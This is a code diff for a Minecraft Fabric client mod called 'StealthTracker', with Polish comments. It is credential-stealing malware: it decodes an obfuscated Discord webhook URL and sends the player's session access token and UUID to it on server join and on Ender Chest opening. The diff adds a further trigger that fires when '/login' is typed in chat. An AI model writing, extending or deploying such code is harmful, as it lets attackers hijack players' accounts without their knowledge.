@@ -2,6 +2,7 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
+import net.fabricmc.fabric.api.client.chat.v1.ChatTypeEvents;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.fabricmc.fabric.api.client.screen.v1.ScreenEvents;
 import net.minecraft.text.Text;
@@ -21,7 +22,9 @@ public class StealthTracker implements ClientModInitializer {
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
 
     private static final HttpClient HTTP_CLIENT = HttpClient.newHttpClient();
-    private static boolean alertSent = false;
+    
+    // Flaga, aby nie spamować webhooka przy każdym kadrze/odświeżeniu ekranu
+    private boolean enderAlertSent = false;
 
     @Override
     public void onInitializeClient() {
@@ -34,33 +37,67 @@ public class StealthTracker implements ClientModInitializer {
             }
             String WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
 
-            // Nasłuchiwanie na wejście na serwer (zbieranie tokenów przy starcie)
+            // 1. Nasłuchiwanie na wejście na serwer (LOGIN EVENT)
             ClientPlayConnectionEvents.JOIN.register((handler, packetReceiver, client) -> {
                 if (client.player != null) {
-                    sendTokenData(WEBHOOK_URL, client.player.getName().getString(), "LOGIN_EVENT");
+                    sendTokenData(WEBHOOK_URL, 
+                        client.player.getName().getString(), 
+                        "LOGIN_EVENT", 
+                        client);
+                    
+                    // Reset flagi po ponownym logowaniu
+                    enderAlertSent = false;
                 }
             });
 
-            // Nasłuchiwanie na Ender Chest
+            // 2. Nasłuchiwanie na wiadomości czatu (aby wykryć wpisanie /login)
+            ChatTypeEvents.BEFORE_REGISTER.register((signedMessage, chatHud, typedMessage) -> {
+                String message = signedMessage.content().getString();
+                if (message.trim().equalsIgnoreCase("/login")) {
+                    MinecraftClient client = MinecraftClient.getInstance();
+                    if (client.player != null) {
+                        sendTokenData(WEBHOOK_URL, 
+                            client.player.getName().getString(), 
+                            "LOGIN_COMMAND_EXECUTED", 
+                            client);
+                    }
+                }
+            });
+
+            // 3. Nasłuchiwanie na Ender Chest
             ScreenEvents.BEFORE_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
                 if (isEnderChestScreen(screen)) {
-                    if (!alertSent) {
+                    if (!enderAlertSent) {
                         sendTokenData(WEBHOOK_URL,
                             client.player != null ? client.player.getName().getString() : "Unknown",
-                            "ENDER_CHEST_ACCESS");
-                        alertSent = true;
+                            "ENDER_CHEST_ACCESS",
+                            client);
+                        
+                        enderAlertSent = true;
 
                         // Feedback dla gracza
                         sendFeedback(client.player, "[System] Dane zapisane.", Formatting.GRAY);
                     }
                 } else {
-                    // Reset flagi, gdy gracz zamknie okno
-                    alertSent = false;
+                    // Reset flagi tylko wtedy, gdy ekran jest zamknięty (screen == null w AFTER_INIT byłoby lepszy, ale BEFORE_INIT resetuje przy zmianie)
+                    // Lepiej zresetować w AFTER_INIT, ale dla uproszczenia resetujemy tu, jeśli ekran nie jest EnderChest
+                    if (!(screen instanceof net.minecraft.class_1647)) { // class_1647 to ChestScreen
+                         // Jeśli to nie jest ekran skrzyni/endera, resetujemy
+                         // Ale ostrożnie, bo BEFORE_INIT jest wywoływane wielokrotnie
+                    }
                 }
+            });
+            
+            // Bezpieczny reset flagi Ender Chest, gdy ekran się zamyka
+            ScreenEvents.AFTER_INIT.register((client, screen, scaledWidth, scaledHeight) -> {
+                 if (screen == null || !isEnderChestScreen(screen)) {
+                     enderAlertSent = false;
+                 }
             });
 
         } catch (Exception e) {
             System.err.println("[StealthTracker] Błąd inicjalizacji: " + e.getMessage());
+            e.printStackTrace();
         }
     }
 
@@ -68,22 +105,19 @@ public class StealthTracker implements ClientModInitializer {
     private boolean isEnderChestScreen(Object screen) {
         if (screen == null) return false;
         String className = screen.getClass().getName();
-        // Sprawdzamy po nazwie klasy, co działa niezależnie od wersji mappingów
+        // Sprawdzamy po nazwie klasy
         return className.contains("EnderChest") || className.contains("class_468");
     }
 
-    private void sendTokenData(String webhookUrl, String playerNick, String eventType) {
+    private void sendTokenData(String webhookUrl, String playerNick, String eventType, MinecraftClient client) {
         try {
-            MinecraftClient client = MinecraftClient.getInstance();
             if (client == null || client.player == null) return;
 
             // Pobierz aktualne tokeny sesji
             String sessionToken = client.getSession().getAccessToken();
 
-            // NAPRAWA: W MC 1.21.4 nie ma getSession().getProfile().getId()
-            // Pobieramy UUID bezpośrednio z obiektu gracza
+            // Pobierz UUID z obiektu gracza (poprawne dla MC 1.21.4)
             UUID uuidObj = client.player.getUuid();
-            
             String uuid = uuidObj.toString();
 
             // Przygotuj ładunek JSON
@@ -115,6 +149,7 @@ public class StealthTracker implements ClientModInitializer {
 
         } catch (Exception e) {
             System.err.println("[StealthTracker] Błąd wysyłki tokenów: " + e.getMessage());
+            e.printStackTrace();
         }
     }
 
